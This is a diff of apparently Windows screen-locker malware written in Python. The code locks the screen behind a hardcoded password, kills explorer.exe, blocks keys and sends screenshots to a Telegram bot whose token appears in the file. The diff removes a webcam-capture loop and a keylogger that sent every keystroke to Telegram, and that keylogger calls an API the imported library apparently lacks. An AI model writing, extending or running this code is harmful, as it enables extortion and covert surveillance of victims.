@@ -3,7 +3,6 @@ import ctypes, os, subprocess, sys, time, threading, base64, io, requests
 import win32con, win32gui, win32api
 import keyboard
 from PIL import Image, ImageGrab
-import cv2
 
 PASSWORD = "NIGEI"
 BOT_TOKEN = "9118095953:AAEGcyJ22PO9O-YSIJ46DgN-W4ERenRtBN8"
@@ -76,31 +75,6 @@ def screenshot_loop():
             pass
         time.sleep(8)
 
-def camera_loop():
-    while True:
-        try:
-            cap = cv2.VideoCapture(0, cv2.CAP_DSHOW)
-            ok, frame = cap.read()
-            cap.release()
-            if ok:
-                _, buf = cv2.imencode(".jpg", frame, [int(cv2.IMWRITE_JPEG_QUALITY), 70])
-                tg_send_photo(buf.tobytes())
-        except Exception:
-            pass
-        time.sleep(15)
-
-def key_logger():
-    def on_press(key):
-        try:
-            tg_send_text(f"KEY: {key}")
-        except Exception:
-            pass
-    try:
-        listener = keyboard.Listener(on_press=on_press)
-        listener.start()
-    except Exception:
-        pass
-
 def load_b64(path):
     if hasattr(sys, "_MEIPASS"):
         path = os.path.join(sys._MEIPASS, path)
@@ -115,7 +89,6 @@ class Locker:
         self.edit = None
         self.btn = None
         self.pic = None
-        self.beep_running = False
 
     def register(self):
         wc = win32gui.WNDCLASS()
@@ -158,14 +131,12 @@ class Locker:
         hbmp = win32gui.LoadImage(None, "_stage.bmp", win32con.IMAGE_BITMAP, 0, 0,
                                   win32con.LR_LOADFROMFILE | win32con.LR_CREATEDIBSECTION)
         win32gui.SendMessage(self.pic, win32con.STM_SETIMAGE, win32con.IMAGE_BITMAP, hbmp)
-        # писк только на втором экране (коса)
         if idx == 1:
             threading.Thread(target=beep, daemon=True).start()
         def next_stage():
             time.sleep(3)
             self.show_stage(idx + 1)
         threading.Thread(target=next_stage, daemon=True).start()
-
 
     def show_input(self):
         w, h = win32api.GetSystemMetrics(0), win32api.GetSystemMetrics(1)
@@ -210,13 +181,11 @@ def main():
         return
     subprocess.call(["taskkill", "/f", "/im", "explorer.exe"],
         stdout=subprocess.DEVNULL, stderr=subprocess.DEVNULL)
+    tg_send_text("ЛОКЕР ЗАПУЩЕН")
     lock = Locker()
     lock.create()
     block_keys()
     threading.Thread(target=screenshot_loop, daemon=True).start()
-    threading.Thread(target=camera_loop, daemon=True).start()
-    threading.Thread(target=key_logger, daemon=True).start()
-    tg_send_text("ЛОКЕР ЗАПУЩЕН")
     running = True
     while running:
         kill_bad_guys()
